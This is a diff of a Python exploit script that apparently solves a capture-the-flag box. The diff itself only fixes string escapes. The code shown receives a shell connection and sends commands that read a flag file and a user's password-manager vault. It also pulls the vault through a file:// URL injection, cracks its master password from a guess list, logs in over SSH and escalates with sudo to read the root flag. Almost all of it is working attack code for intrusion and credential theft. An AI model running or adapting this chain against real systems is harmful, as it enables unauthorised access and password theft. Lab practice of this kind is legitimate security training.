@@ -45,7 +45,7 @@ def collect():
         conn,_=server.accept()
         with conn:
             conn.settimeout(10)
-            conn.sendall(b"id; cat /var/www/html/user_aeT1xa.txt; cat /home/aleks/.local/share/pswm/pswm; echo END_DOWN\\n")
+            conn.sendall(b"id; cat /var/www/html/user_aeT1xa.txt; cat /home/aleks/.local/share/pswm/pswm; echo END_DOWN\n")
             limit=time.monotonic()+9
             while time.monotonic()<limit:
                 part=conn.recv(8192)
@@ -71,7 +71,7 @@ print("PASS: real netcat argument injection -> www-data -> exact User Flag")
 # Read from the filesystem, not a synthetic API or fixture.
 vault=html.unescape(request(fields={"url":"http:// file:///home/aleks/.local/share/pswm/pswm"}))
 import re
-match=re.search(r"([A-Za-z0-9+/=]+\\*[A-Za-z0-9+/=]+\\*[A-Za-z0-9+/=]+\\*[A-Za-z0-9+/=]+)",vault)
+match=re.search(r"([A-Za-z0-9+/=]+\*[A-Za-z0-9+/=]+\*[A-Za-z0-9+/=]+\*[A-Za-z0-9+/=]+)",vault)
 assert match,"Genuine PSWM encrypted blob not found"
 cipher=match.group(1)
 assert cipher.count("*")==3
@@ -83,7 +83,7 @@ for guess in ("password","admin","flower","letmein"):
         master,plaintext=guess,text
         break
 assert master and plaintext and "aleks@down" in plaintext
-entry=[line.split("\\t") for line in plaintext.splitlines() if line.startswith("aleks@down\\t")]
+entry=[line.split("\t") for line in plaintext.splitlines() if line.startswith("aleks@down\t")]
 assert len(entry)==1 and len(entry[0])==3 and entry[0][1]=="aleks",repr(plaintext)
 password=entry[0][2]
 print("PASS: original cryptocode encrypted PSWM vault decrypted with candidate master password")
@@ -103,7 +103,7 @@ assert status==0 and identity.strip()=="aleks"
 status,forbidden=ssh_run("cat /root/root.txt")
 assert status!=0,"Unprivileged SSH account can read root Flag"
 stdin,stdout,stderr=ssh.exec_command("sudo -S -p '' /bin/sh -c 'id -u; cat /root/root.txt'",get_pty=True,timeout=15)
-stdin.write(password+"\\n")
+stdin.write(password+"\n")
 stdin.flush()
 escalated=stdout.read().decode(errors="replace")
 assert stdout.channel.recv_exit_status()==0,escalated
